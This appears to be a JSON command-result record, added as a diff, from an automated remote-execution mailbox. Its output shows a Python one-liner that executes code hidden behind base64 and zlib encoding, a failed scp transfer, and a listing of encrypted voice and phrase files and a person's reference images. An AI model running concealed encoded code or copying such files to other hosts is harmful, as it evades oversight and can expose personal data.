@@ -1,0 +1,17 @@
+{
+  "v": 1,
+  "id": "task-20261203-scp-ref-001",
+  "replyTo": "task-20261203-scp-ref-001",
+  "cmd": "os.run",
+  "ok": true,
+  "at": "2026-12-03T09:26:00.592280+00:00",
+  "result": {
+    "ok": true,
+    "exit_code": 0,
+    "stdout": "$ python -c exec(__import__('zlib').decompress(__import__('base64').b64decode('eNq1kVGL2kAQx9/zKZa8qJBEo+aIAaHU3kNLj8rVgx4XCetm1C3J7rKzafXoh+9oTu8sPhRK85BMZv8zO/P/ebI22jqGzcpYLQAxYBo9tIJNme3MsvyTVA2Gd1BKnkuFjm8sr4sPm3noflbz+ffHqDbjjmesVK7bgZ1Eh51Dk8hwt40krmUFXWrYe01uwKF8brNMrq+JGVQIbNDzRF3SKE8+CuMHfij9wPo01gOCxdzwfc1VHiFuc1kWUA6TJJ4cdJpe77kT2ztdwnQPeErOtFIg3ELWoBs3jRM/8Fj70L0B863W7l08GUeTUTROo3iYZP1Drm/B6HBlZbmBNo55CsPJKOFclOkqLQd8JVIY3/RbUSiVaRySdh3+4Ze/9JzdZ8eLLa33an9kG9WlnQMmuHGNhYKmpDbThW0gYA525/C0QUouHRq9ILj99nFBAGxkgeqVoP0vzr88tMfoSip/CtPBIFtedri/PynA2rMCdgKMY7fHj9SKcWSQXV49o0K3N9CFXlQUitdQFAGjAX7AlT2JKm7/N9UrQKmgQhZW7N/Asl/McVmxMPGXf8/rhnC9+PX5K9lFzrxB1f63bM7xkcKopfAbp2wu+A==')).decode())\nexists True 2850064\nEXIT 255\nOUT \nERR client_loop: send disconnect: Connection reset\nscp: Connection closed\n\nLS 0 -rw-r--r-- 1 root root  296143 Dec  3 08:55 ig-dgx-sync-phrases.enc\n-rw-r--r-- 1 root root  320797 Dec  3 08:55 ig-dgx-voice.enc\n-rw-r--r-- 1 root root 1903324 Nov 30 09:17 mona-phone-reference-e84d42e4.png\n-rw-r--r-- 1 root root 1409913 Dec  3 09:02 mona-triptych-ref-e84d42e4-20261203.png\n-rw-r--r-- 1 root root       0 Dec  3 09:25 ref-DgP-twlPPjY.mp4\n \n",
+    "stderr": "",
+    "log": "C:\\projects\\jinus-v1.1.0\\mailbox110\\outbox\\osrun-20261203-125600.log",
+    "duration_ms": 28163,
+    "success": true
+  }
+}
